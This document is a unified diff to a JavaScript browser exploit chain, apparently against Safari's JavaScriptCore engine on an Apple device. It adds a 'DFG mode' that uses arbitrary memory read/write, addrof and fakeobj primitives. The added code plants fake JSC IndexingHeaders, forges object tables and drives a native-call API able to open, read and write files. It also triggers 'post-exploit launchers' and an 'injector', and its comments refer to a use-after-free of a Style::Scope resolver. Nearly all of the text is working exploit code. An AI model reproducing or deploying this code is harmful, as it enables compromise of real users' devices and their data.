-      try { adOK = (ownAddrof(window.__EV) === EVc) ? 1 : 0; } catch (e) { adOK = 0; }
-    }
-    function cellOf(o) {
-      var c = adOK ? ownAddrof(o) : null;
-      if (c == null) { try { c = A(o); } catch (e) { c = null; } }
-      return c;
-    }
+    if (!DF) {
+      /* ---- the window's own numbers, from the install's record ---------- */
+      ARR = window.__ARR; HJ = window.__H;
+      try { XA = BigInt(window.w18info.base); } catch (e) { XA = null; }
+      if (XA == null) return bail("noxa", typeof window.w18info);
+      try { HB = BigInt(window.w18info.Hbuf); } catch (e) { HB = null; }
+      try { EVc = BigInt(window.w18info.evCell); } catch (e) { EVc = null; }
+      function wOK() { return alen() === PUB; }
 
-    /* ---- 1. the window's shape, read-only ------------------------------- */
-    var T0 = [0.5], ad0 = null, len0 = alen();
-    try { ad0 = A(T0); } catch (e) {}
-    bc("diag", ["len=" + len0, "h=" + hx(rawR(XA - 8n)), "ad=" + hx(ad0),
-                "own=" + hx(adOK ? ownAddrof(T0) : null), "xa=" + hx(XA),
-                "hb=" + hx(HB), "ev=" + hx(EVc)].join(":"));
-    if (late) return bail("latehook", "len=" + len0);
-
-    /* ---- 2. re-plant the fake IndexingHeader at XA-8 ---------------------
-       nc38a: by /pl/arr the qword at XA-8 is no longer 0x0400000004000000
-       (`ARR.length` read 131073 instead of 0x20000000), so every in-window
-       read the page's closure serves returns undefined and prims' addrof dies
-       inside it.  The store is an element-0 write with V.butterfly := a, so it
-       goes *through* the IndexingHeader at a-8; walk a short ladder down
-       first, then plant the header itself, and verify with ARR.length (which
-       reads that very qword through JSC).
-
-       SubQ Savant #2: an unverified plant is not a plant.  If the header at
-       a-8 is absent/implausible, JSC takes putByIndexBeyondVectorLength ->
-       ensureLength and GROWS V's butterfly; the store then lands in the grown
-       buffer while write64Any still returns true, so the old ladder could call
-       a rung "done" without touching a at all -- and each such store relocates
-       the window further.  So every rung is read first (`h8 = rawR(a-8)`, and
-       only a word that could pass for an IndexingHeader -- publicLength >= 1
-       and vectorLength >= 1 -- opens it), and every store is read back
-       (`rawR(a) === HDR`); the first miss aborts the ladder and leaves the
-       header alone.  No rung standing on anything => ok=0, fail closed. */
-    var steps = 0, rung = 0;
-    function plausible(h) {
-      /* the two 32-bit halves of a JSC IndexingHeader: publicLength,
-         vectorLength.  Both must be non-zero for an indexed store to stay in
-         place instead of growing the buffer. */
-      return h != null && (h >> 32n) >= 1n && (h & 0xffffffffn) >= 1n;
-    }
-    function plant(a) {
-      steps++;
-      if (!plausible(rawR(a - 8n))) return -1;   /* JSC would grow: refuse */
-      var ok = false;
-      try { ok = (W(a, HDR) === true); } catch (e) { ok = false; }
-      if (!ok) return -1;
-      /* the only proof: the qword at a is the header now.  A grown butterfly
-         makes this false even though W() returned true. */
-      return (rawR(a) === HDR) ? 1 : -1;
-    }
-    function heal() {
-      var k, a, base = -1, r;
-      if (wOK()) return 1;
-      /* the deepest rung we may enter is the one whose predecessor already
-         carries a passable header (rung k writes XA-8k, needs XA-8(k+1)) */
-      for (k = 5; k >= 2; k--) {
-        if (plausible(rawR(XA - 8n * BigInt(k + 1)))) { base = k; break; }
+      /* ---- a raw 8-byte read that does not use the page's read64 closure --
+         `retarget(a)` writes V's m_butterfly through P2 (layout independent),
+         one element-0 read then yields the 8 bytes at `a` as a double, and
+         `restorePtr()` puts V back at XA.  It is prims' own rr() path minus the
+         `inside(a) -> wr -> winRead` shortcut, which is exactly the step that
+         dies when the fake IndexingHeader at XA-8 is not the planted one. */
+      /* (RT/RP are NOT the evidence arrays above: those are BL/BV/RR/RT, so the
+         two primitive handles get their own names.) */
+      var RTG = window.retarget, RSP = window.restorePtr;
+      var RIDX = ["0", "1", "2", "3"];
+      rawK = function (a, k) {
+        if (typeof RTG !== "function" || typeof RSP !== "function" || ARR == null) return null;
+        var v;
+        try { if (!RTG(a)) return null; } catch (e) { return null; }
+        try { v = ARR[RIDX[k]]; } catch (e) { v = null; }
+        try { RSP(); } catch (e) {}
+        return (typeof v === "number") ? bits(v) : null;
+      };
+      var WINEND = XA + BigInt(PUB) * 8n;
+      rawR = function (a) {
+        /* nc66: read the qword at a using element k with butterfly a-8k, so the
+           IndexingHeader may be any plausible qword at a-8(k+1).  On Air the
+           post-repair JSC heap is in the 0x74c... cage and a cell field at
+           cell+0x10 used to fail k=0 when m_butterfly at cell+8 was 0;
+           k=1 stands on the cell's own JSCell header at cell.  When the window
+           header is verified and a is inside [XA, XA+PUB*8), use the page's own
+           read64 closure first (no local header needed, exact raw qword). */
+        if (a == null) return null;
+        if ((a >> 56n) === 0n && wOK() && a >= XA && a < WINEND) {
+          try { var wv = window.read64(a);
+                if (wv != null) return BigInt(wv); } catch (e) {}
+        }
+        for (var k = 0; k < 4; k++) {
+          var base = (k === 0) ? a : (a - 8n * BigInt(k));
+          if (base < 0n) break;
+          var r = rawK(base, k);
+          if (r !== null) return r;
+        }
+        return null;
+      };
+      /* addrof without the window: H's butterfly (Hbuf) is a real JSC butterfly
+         whose IndexingHeader is JSC's own, so `H[0] = o` followed by one raw read
+         at Hbuf is the cell pointer -- prims' addrof's two steps, with the page
+         read64 replaced by rawR.  Validated once against w18info.evCell, the
+         event cell the page published. */
+      function ownAddrof(o) {
+        if (ARR == null || HB == null || HJ == null) return null;
+        try { HJ[0] = o; } catch (e) { return null; }
+        return rawR(HB);
       }
-      if (base < 0 && plausible(rawR(XA - 16n))) base = 1;
-      if (base < 0) return 0;
-      rung = base;
-      for (k = base; k >= 1; k--) {
-        a = XA - 8n * BigInt(k);
-        if (rawR(a) === HDR) continue;           /* rung already carries it */
-        r = plant(a);
-        if (r !== 1) return 0;                   /* abort on the first miss */
+      if (EVc != null && HB != null && window.__EV) {
+        try { adOK = (ownAddrof(window.__EV) === EVc) ? 1 : 0; } catch (e) { adOK = 0; }
       }
-      return wOK() ? 1 : 0;
+      cellOf = function (o) {
+        var c = adOK ? ownAddrof(o) : null;
+        if (c == null) { try { c = A(o); } catch (e) { c = null; } }
+        return c;
+      };
+
+      /* ---- 1. the window's shape, read-only ----------------------------- */
+      var T0 = [0.5], ad0 = null, len0 = alen();
+      try { ad0 = A(T0); } catch (e) {}
+      bc("diag", ["len=" + len0, "h=" + hx(rawR(XA - 8n)), "ad=" + hx(ad0),
+                  "own=" + hx(adOK ? ownAddrof(T0) : null), "xa=" + hx(XA),
+                  "hb=" + hx(HB), "ev=" + hx(EVc)].join(":"));
+      if (late) return bail("latehook", "len=" + len0);
+
+      /* ---- 2. re-plant the fake IndexingHeader at XA-8 ------------------
+         nc38a: by /pl/arr the qword at XA-8 is no longer 0x0400000004000000
+         (`ARR.length` read 131073 instead of 0x20000000), so every in-window
+         read the page's closure serves returns undefined and prims' addrof dies
+         inside it.  The store is an element-0 write with V.butterfly := a, so it
+         goes *through* the IndexingHeader at a-8; walk a short ladder down
+         first, then plant the header itself, and verify with ARR.length (which
+         reads that very qword through JSC).
+
+         SubQ Savant #2: an unverified plant is not a plant.  If the header at
+         a-8 is absent/implausible, JSC takes putByIndexBeyondVectorLength ->
+         ensureLength and GROWS V's butterfly; the store then lands in the grown
+         buffer while write64Any still returns true, so the old ladder could call
+         a rung "done" without touching a at all -- and each such store relocates
+         the window further.  So every rung is read first (`h8 = rawR(a-8)`, and
+         only a word that could pass for an IndexingHeader -- publicLength >= 1
+         and vectorLength >= 1 -- opens it), and every store is read back
+         (`rawR(a) === HDR`); the first miss aborts the ladder and leaves the
+         header alone.  No rung standing on anything => ok=0, fail closed. */
+      var steps = 0, rung = 0;
+      function plausible(h) {
+        /* the two 32-bit halves of a JSC IndexingHeader: publicLength,
+           vectorLength.  Both must be non-zero for an indexed store to stay in
+           place instead of growing the buffer. */
+        return h != null && (h >> 32n) >= 1n && (h & 0xffffffffn) >= 1n;
+      }
+      function plant(a) {
+        steps++;
+        if (!plausible(rawR(a - 8n))) return -1;   /* JSC would grow: refuse */
+        var ok = false;
+        try { ok = (W(a, HDR) === true); } catch (e) { ok = false; }
+        if (!ok) return -1;
+        /* the only proof: the qword at a is the header now.  A grown butterfly
+           makes this false even though W() returned true. */
+        return (rawR(a) === HDR) ? 1 : -1;
+      }
+      heal = function () {
+        var k, a, base = -1, r;
+        if (wOK()) return 1;
+        /* the deepest rung we may enter is the one whose predecessor already
+           carries a passable header (rung k writes XA-8k, needs XA-8(k+1)) */
+        for (k = 5; k >= 2; k--) {
+          if (plausible(rawR(XA - 8n * BigInt(k + 1)))) { base = k; break; }
+        }
+        if (base < 0 && plausible(rawR(XA - 16n))) base = 1;
+        if (base < 0) return 0;
+        rung = base;
+        for (k = base; k >= 1; k--) {
+          a = XA - 8n * BigInt(k);
+          if (rawR(a) === HDR) continue;           /* rung already carries it */
+          r = plant(a);
+          if (r !== 1) return 0;                   /* abort on the first miss */
+        }
+        return wOK() ? 1 : 0;
+      };
+      w = heal();
+      bc("win", ["len0=" + len0, "len1=" + alen(), "h=" + hx(rawR(XA - 8n)),
+                 "ok=" + w, "st=" + steps, "rung=" + rung,
+                 "h16=" + hx(rawR(XA - 16n))].join(":"));
+    } else {
+      /* DFG mode: direct arbitrary read/write, no fake window and no heal. */
+      rawR = function (a) {
+        if (a == null) return null;
+        try {
+          var v = R(a);
+          return (v == null) ? null : BigInt(v);
+        } catch (e) { return null; }
+      };
+      cellOf = function (o) {
+        try {
+          var c = A(o);
+          return (c == null) ? null : BigInt(c);
+        } catch (e) { return null; }
+      };
+      heal = function () { return 1; };
     }
-    var w = heal();
-    bc("win", ["len0=" + len0, "len1=" + alen(), "h=" + hx(rawR(XA - 8n)),
-               "ok=" + w, "st=" + steps, "rung=" + rung,
-               "h16=" + hx(rawR(XA - 16n))].join(":"));
 
     /* ---- 3. the fake table: 14 doubles (0x70), butterfly = Tb ------------ */
     var T = [], Tc = null, Tb = null, ad2 = null;
@@ -411,8 +476,18 @@
     try { ad2 = A(T); } catch (e) {}
     Tc = cellOf(T);
     Tb = (Tc == null) ? null : rawR(Tc + 8n);
-    bc("diag2", ["ad=" + hx(ad2), "adok=" + adOK, "own=" + hx(Tc),
-                 "tb=" + hx(Tb), "len=" + alen()].join(":"));
+    if (DF) {
+      w = 1;
+      var qT0 = (Tb == null) ? null : rawR(Tb);
+      bc("diag", ["mode=dfg", "ad=" + hx(ad2), "own=" + hx(Tc),
+                  "tb=" + hx(Tb), "q0=" + hx(qT0)].join(":"));
+      if (Tb != null && qT0 !== bits(T[0])) {
+        return bail("dftb", "q=" + hx(qT0) + " want=" + hx(bits(T[0])));
+      }
+    } else {
+      bc("diag2", ["ad=" + hx(ad2), "adok=" + adOK, "own=" + hx(Tc),
+                   "tb=" + hx(Tb), "len=" + alen()].join(":"));
+    }
     if (Tb == null || (Tb & 7n) !== 0n) return bail("notb", hx(Tb));
 
     /* ---- 4. the live UText: two measured chains, two measured forms ------
@@ -597,12 +672,17 @@
       /* nc66l: use the retarget reader (preallocated RIDX strings, no
          window/ISLOT large-index path) so a 0x1e... cache address cannot be
          refused by the page's sparse slot-string cache.  As in rawR, element k
-         rides on butterfly a-8k so the qword AT a is the one returned. */
-      for (kk = 0; kk < 4; kk++) {
-        base = (kk === 0) ? a : (a - 8n * BigInt(kk));
-        if (base < 0n) break;
-        v = rawK(base, kk);
-        if (v !== null) break;
+         rides on butterfly a-8k so the qword AT a is the one returned.  DFG
+         mode has a direct read, so there is no retarget step to do. */
+      if (DF) {
+        try { v = R(a); } catch (e) { v = null; }
+      } else {
+        for (kk = 0; kk < 4; kk++) {
+          base = (kk === 0) ? a : (a - 8n * BigInt(kk));
+          if (base < 0n) break;
+          v = rawK(base, kk);
+          if (v !== null) break;
+        }
       }
       if (x === prop) { probeRaw = (v === null) ? null : (v & M);
                         probeWant = TBL.stat64.target + x; }
@@ -778,6 +858,45 @@
     window.__pg = { g: 1, S: S, Tb: Tb, T: T, pf: pf, ut: u, it1: it1, s1: s1,
                     TXT: TXT, h: heal, Ssrc: Ssrc, pfs: pfs };
     if (!mount()) return bail("noncx", "");
+    if (DF) {
+      /* DFG mode writes through the check-free wasm alias, not the old
+         page's retargeted JSArray store.  That JSArray store also updated the
+         IndexingHeader at a-8: each u32 lane is clamped to at least 1.  The
+         euid/ID rows need that old side effect (BreakCache+0x10 start index
+         0 -> 1 makes the second containing() hit the populated cache instead
+         of looping in populateNear).  Reproduce it for every V() store so
+         the rows see the same memory they saw on the old chain. */
+      try {
+        var NC0 = window.NCX, V0 = NC0.V;
+        NC0.V = function (a, x) {
+          var pgv = window.__pg;
+          if (typeof a === "bigint" && pgv && pgv.Tb != null &&
+              a === pgv.Tb + 0x10n) {
+            /* Old-chain tfill read pf+0x10 through the retarget reader, whose
+               IndexingHeader at pf+8 is zero, so the clone slot became the
+               live nativeLength pointer (nl).  DFG's direct read returns the
+               real clone function, which would make the clone rows clone the
+               planted source UText.  Keep the old table shape. */
+            var nlv = rawR(pgv.pf + 0x18n);
+            if (nlv != null) x = nlv;
+          }
+          var rv = V0(a, x);
+          if (rv === 1) {
+            try {
+              var hh = rawR(a - 8n);
+              if (hh != null) {
+                var lo = hh & 0xffffffffn, hi = hh >> 32n;
+                if (lo === 0n || hi === 0n) {
+                  W(a - 8n, (lo === 0n ? 1n : lo) |
+                             ((hi === 0n ? 1n : hi) << 32n));
+                }
+              }
+            } catch (e) {}
+          }
+          return rv;
+        };
+      } catch (e) {}
+    }
     try { mountSys(); } catch (e) { try { console.log("nc/sys " + e); } catch (x) {} }
 
     /* RESEARCH.md §3.3.3 P1.9: pre-reify the Intl statics BEFORE the rows --
@@ -815,8 +934,23 @@
       try { bc("g1_err", String(eG && eG.message || eG)); } catch (eH) {}
     }
 
+    var DFGROWS = null, ran = 0;
+    if (DF) {
+      try {
+        var dfgqs = String((window.location && window.location.search) || "");
+        var dfgm = /(?:^|[?&])dfgrows=([^&]*)/.exec(dfgqs);
+        if (dfgm) {
+          DFGROWS = {};
+          var dfgl = decodeURIComponent(dfgm[1]).split(",");
+          for (var dfgi = 0; dfgi < dfgl.length; dfgi++)
+            if (dfgl[dfgi]) DFGROWS[dfgl[dfgi]] = 1;
+        }
+      } catch (eDF) {}
+    }
+
     if (!g1only) for (i = 0; i < ROWS.length; i++) {
       var tag = ROWS[i][0], r = null, err = null;
+      if (DFGROWS && !DFGROWS[tag]) continue;
       /* the header is the rows' window: keep it, and stop rather than run a
          row against a window the verified ladder could not restore */
       if (!heal()) return bail("nowin", "row=" + i + " len=" + alen());
@@ -826,6 +960,7 @@
       p = err ? ("x:" + err) : ((r && r.v != null) ? r.v : (r == null ? "null" : r));
       RR[i] = p;                                  /* evidence: same string */
       bc(tag, p);
+      ran++;
     }
 
     /* ---- the same verdicts, as decimal, in one additive beacon -----------
@@ -867,7 +1002,7 @@
     }
     s = sumline();
     if (s) bc("sum", s);
-    bc("done", ROWS.length);
+    if (DF) bc("done", ran); else bc("done", ROWS.length);
   }
 
   /* The hooks call this, synchronously, inside the /pl/arr call (or, late,
@@ -884,6 +1019,38 @@
     try { queueUI(); } catch (e) {}
     if (boom) throw boom;
   }
+
+  /* DFG mode's explicit entry: the DFG stage page calls this once after the
+     adapter self-test, instead of waiting for the old /pl/arr hook (which
+     does not exist on the DFG page).  The panel stays opt-in (?show=1), as
+     before; after the rows, run the old QEND post-exploit launchers. */
+  function runRowsDFG() {
+    if (armed) return "already";
+    armed = 1;
+    var boom = null;
+    t0 = now();
+    try { runRows(false, true); } catch (e) { boom = e; }
+    t1 = now();
+    BOOM = boom;
+    try { queueUI(); } catch (e) {}
+    if (!boom && window.__pg && window.__pg.g === 1) {
+      /* DFG has no old chain-page QEND: run the post-exploit launchers here,
+         in the same order the old QEND wrapper used (Load Browser button,
+         sys_extras b2/coreipc, then the Halfboard injector/watch). */
+      try { if (typeof window.__ncFbBoot === "function") window.__ncFbBoot(); } catch (e) {}
+      try { if (SYSEXTRAS) ncSysExtras(); } catch (e) {}
+      try { if (HALFAUTO) ncHalfboard(); } catch (e) {}
+    }
+    if (boom) {
+      try {
+        window.beacon(NTAG + "/throw",
+                      String(boom && boom.stack || boom).slice(0, 240));
+      } catch (x) {}
+      return "x:" + String(boom && boom.message || boom);
+    }
+    return "ok";
+  }
+  window.__ncDfgStart = runRowsDFG;
 
   /* One row by index, for the Inspector on a live gate: `__nc.runRow(0)` runs
      the read-only slot row only (it plants nothing and fires nothing).
@@ -903,6 +1070,7 @@
     try { return ROWS[i][1](); } catch (e) { return "x:" + String(e && e.message || e); }
   }
   function run() {
+    if (DFGENV && window.DFG && window.DFG.ready === true) return runRowsDFG();
     if (restored && window.__ncUnsafe !== true) {
       return "refused: landed (V.butterfly=Barr); runRow(0) is safe, or set " +
              "window.__ncUnsafe=true for a full re-run and reload afterwards";
@@ -943,7 +1111,7 @@
        window.sys slot census above stays the libc rung set).  JGQ caches
        the gated slot qwords; nothing is read at mount -- each call (and
        status()/jscGate()) re-gates live. */
-    var JSC_TAB = TBL.jsc || {}, JGQ = {};
+    var JSC_TAB = TBL.jsc || {}, JGQ = {}, DA_TAB = TBL.da || null;
     var V = X.V, bits = X.bits, mkf = X.f;
     /* P1.9: the same pre-reify warm-up the row loop does -- the API can be
        mounted long after the rows (the eval-socket hold), so warm here too
@@ -1620,6 +1788,25 @@
                codeWant: (d && d.code != null) ? hxq(BigInt(d.code)) : null,
                ok: ok };
     }
+    function daInfo() {
+      var d = DA_TAB, q = null, code = null, cok = null, want = null,
+          ok = false, slot = 0n, cmask = 0xffffffffffffffffn;
+      if (d) {
+        slot = BigInt(d.slot);
+        want = BigInt(d.target) + S;
+        if (d.cmask != null) cmask = BigInt(d.cmask);
+        q = R(slot + S);
+        if (q != null && (q & M) === want) {
+          try { code = rdQ(want); } catch (x) { code = null; }
+          if (d.code != null)
+            cok = code != null && (code & cmask) === BigInt(d.code);
+        }
+        ok = q != null && (q & M) === want &&
+             (d.code == null || cok === true);
+      }
+      return { name: "da", slot: slot, target: want, qword: q,
+               code: code, ok: ok };
+    }
     function memop(kind, dst, a, count, opts) {
       opts = opts || {};
       var key = kind === "memset" ? "memfill" : "memcopy";
@@ -2085,9 +2272,9 @@
                          "second call (page remains tracked)" };
         var gi = muInfo();
         var gInv = jscInfo("invoke");
-        var qDA = R(0x1e8fe5fc8n + S);
-        var gDA = qDA != null && (qDA & M) === 0x184191238n + S &&
-                  rdQ(0x184191238n + S) === 0xb40000c8f9400008n;
+        var di = daInfo();
+        var qDA = di.qword;
+        var gDA = di.ok;
         var gates = { munmap: gi.ok, invoke: gInv.ok, DA: gDA };
         if (!gi.ok || !gInv.ok || !gDA) {
           return { ok: false, e: "gate",
@@ -4371,7 +4558,7 @@
   var STY = {
     h1: "font:700 19px/1.35 ui-sans-serif,system-ui;margin:0 0 8px",
     hd: "font:700 16px/1.4 ui-sans-serif,system-ui;margin:20px 0 2px",
-    ln: "white-space:pre-wrap;word-break:break-all",
+    ln: "white-space:pre-wrap;overflow-wrap:anywhere;word-break:normal",
     m: "color:#9fb0c3",
     pass: "color:#3fb950", fail: "color:#ff7b72", warn: "color:#d29922",
     fl: "color:#dbe9ff;background:#12243b;border:1px solid #2f81f7;" +
@@ -4901,6 +5088,11 @@
     if (sysExtrasLoaded) return;
     sysExtrasLoaded = 1;
     try {
+      if (!window.__ncSysExtrasSupported) {
+        window.__ncSysExtrasAuto = {state: "unsupported-build",
+          build: TBL.build || "", b2: false, coreipc: false};
+        return;
+      }
       var sy = window.sys || window.NCSYS || null;
       if (!sy || (typeof sy !== "object" && typeof sy !== "function")) {
         window.__ncSysExtrasAuto = {state: "no-sys", b2: false, coreipc: false};
@@ -4919,6 +5111,10 @@
         var s2 = window.sys || window.NCSYS || null;
         window.__ncSysExtrasAuto = {state: "loaded",
           b2: !!(s2 && s2.b2), coreipc: !!(s2 && s2.coreipc)};
+        try {
+          if (typeof window.__ncRefreshTmpRoot === "function")
+            window.__ncRefreshTmpRoot();
+        } catch (eTmp) {}
       };
       se.onerror = function () {
         window.__ncSysExtrasLoading = 0;
@@ -4964,7 +5160,8 @@
       word = "ERROR";
       tl = "runOnce threw: " + String(boom && boom.message || boom);
     } else if (done) {
-      word = nbad ? "PARTIAL" : "CHAIN COMPLETED";
+      word = nbad ? "PARTIAL"
+                  : (DFGENV ? "DFG CHAIN COMPLETED" : "CHAIN COMPLETED");
       cls = nbad ? "warn" : "pass";   /* warn rows (the expected denials)
                                          do not block COMPLETED */
       tl = nok + " of " + ROWS.length + " rows returned a verdict" +
@@ -4982,13 +5179,23 @@
       (t1 ? Math.round(t1 - t0) + " ms" : "not run") + " \u00b7 table " + TBL.key +
       (TBL.build ? " \u00b7 build " + TBL.build : "") +
       (TBL.model ? " \u00b7 model " + TBL.model : ""));
-    line(root, "ln m", "landing w18ready=" + (!!window.w18ready) +
-      " w18status=" + String(window.w18status) +
-      " \u00b7 read64Any=" + typeof window.read64Any +
-      " write64Any=" + typeof window.write64Any +
-      " read64=" + typeof window.read64 +
-      " addrof=" + typeof window.addrof +
-      " fakeobj=" + typeof window.fakeobj);
+    if (DFGENV) {
+      line(root, "ln m", "landing dfg=" +
+        ((window.DFG && window.DFG.ready === true) ? "ready" : "not-ready") +
+        " \u00b7 read64Any=" + typeof window.read64Any +
+        " write64Any=" + typeof window.write64Any +
+        " read64=" + typeof window.read64 +
+        " addrof=" + typeof window.addrof +
+        " fakeobj=" + typeof window.fakeobj);
+    } else {
+      line(root, "ln m", "landing w18ready=" + (!!window.w18ready) +
+        " w18status=" + String(window.w18status) +
+        " \u00b7 read64Any=" + typeof window.read64Any +
+        " write64Any=" + typeof window.write64Any +
+        " read64=" + typeof window.read64 +
+        " addrof=" + typeof window.addrof +
+        " fakeobj=" + typeof window.fakeobj);
+    }
     line(root, "ln m", window.__pg
       ? "gate S=" + hexs(window.__pg.S) + " = " + String(window.__pg.S) +
         " (" + (window.__pg.Ssrc || "?") +
@@ -5014,21 +5221,23 @@
        reports QSEEN stashed at hook time are the timeline of what ran inside
        it.  Read-only like the rest of the panel: no interaction, no timer,
        and nothing here ran inside the window itself. */
-    line(root, "sep", "");
-    line(root, "hd", "quiet window \u00b7 parent DOM hidden from " +
-      "/cont/quiesce_pre to this panel");
-    if (QSEEN.length) {
-      for (i = 0; i < QSEEN.length; i++) {
-        line(root, "ln m", "  " + QSEEN[i]);
+    if (!DFGENV) {
+      line(root, "sep", "");
+      line(root, "hd", "quiet window \u00b7 parent DOM hidden from " +
+        "/cont/quiesce_pre to this panel");
+      if (QSEEN.length) {
+        for (i = 0; i < QSEEN.length; i++) {
+          line(root, "ln m", "  " + QSEEN[i]);
+        }
+      } else {
+        line(root, "ln m", "  (no /q1 or /q2 report reached the glue: quiet " +
+          "mode off, or ?nc=1 absent)");
       }
-    } else {
-      line(root, "ln m", "  (no /q1 or /q2 report reached the glue: quiet " +
-        "mode off, or ?nc=1 absent)");
+      line(root, "ln", "why blank: ?iso=1 hides <html> right before the aimed " +
+        "free, so no style/layout pass can reach the dangling Style::Scope " +
+        "resolver -- this panel is the first thing painted since " +
+        "(RESEARCH.md §1.7.1)");
     }
-    line(root, "ln", "why blank: ?iso=1 hides <html> right before the aimed " +
-      "free, so no style/layout pass can reach the dangling Style::Scope " +
-      "resolver -- this panel is the first thing painted since " +
-      "(RESEARCH.md §1.7.1)");
 
     /* -- one block per native-call row ----------------------------------- */
     for (i = 0; i < ROWS.length; i++) {
@@ -5065,22 +5274,35 @@
     }
 
     /* -- footer: the page is the attach surface, not this panel ---------- */
-    line(root, "fl", "page is live: attach Safari Web Inspector (Settings \u203a " +
-      "Safari \u203a Advanced \u203a Web Inspector, then Develop \u203a this Air " +
-      "\u203a this page) and call the page's own globals: " +
-      "read64Any(addr) write64Any(addr, qword) read64(addr) write64(addr, qword) " +
-      "addrof(obj) fakeobj(cell) window.__fake window.__D " +
-      "window.sys (the interactive native-call API: sys.help() lists the calls; " +
-      "sys.stat64(path)/getcwd()/urandom(n)/access(path)/probe/open/close/read/write) " +
-      "window.__nc.runRow(i) window.__nc.rows. " +
-      "After the landing V.butterfly is Barr again, so runRow(0) (the " +
-      "read-only slot probe) is the safe re-entry: __nc.run() and runRow(i>0) " +
-      "refused until window.__ncUnsafe=true is set by hand, because a second " +
-      "heal would retarget XA-8 and destroy Barr. " +
-      "This panel is a log: nothing here interacts, navigates or reloads.");
+    if (DFGENV) {
+      line(root, "fl", "page is live: attach Safari Web Inspector (Settings \u203a " +
+        "Safari \u203a Advanced \u203a Web Inspector, then Develop \u203a this device " +
+        "\u203a this page) and call the page's own globals: " +
+        "read64Any(addr) write64Any(addr, qword) read64(addr) write64(addr, qword) " +
+        "addrof(obj) fakeobj(cell) " +
+        "window.sys (the interactive native-call API: sys.help() lists the calls; " +
+        "sys.stat64(path)/getcwd()/urandom(n)/access(path)/probe/open/close/read/write) " +
+        "window.__nc.runRow(i) window.__nc.rows. " +
+        "DFG runs are one-shot per page realm; reload for a fresh context. " +
+        "This panel is a log: nothing here interacts, navigates or reloads.");
+    } else {
+      line(root, "fl", "page is live: attach Safari Web Inspector (Settings \u203a " +
+        "Safari \u203a Advanced \u203a Web Inspector, then Develop \u203a this Air " +
+        "\u203a this page) and call the page's own globals: " +
+        "read64Any(addr) write64Any(addr, qword) read64(addr) write64(addr, qword) " +
+        "addrof(obj) fakeobj(cell) window.__fake window.__D " +
+        "window.sys (the interactive native-call API: sys.help() lists the calls; " +
+        "sys.stat64(path)/getcwd()/urandom(n)/access(path)/probe/open/close/read/write) " +
+        "window.__nc.runRow(i) window.__nc.rows. " +
+        "After the landing V.butterfly is Barr again, so runRow(0) (the " +
+        "read-only slot probe) is the safe re-entry: __nc.run() and runRow(i>0) " +
+        "refused until window.__ncUnsafe=true is set by hand, because a second " +
+        "heal would retarget XA-8 and destroy Barr. " +
+        "This panel is a log: nothing here interacts, navigates or reloads.");
+    }
 
     return UI.root;
   }
 
-  arm();
+  if (!DFGENV) arm();
 })();
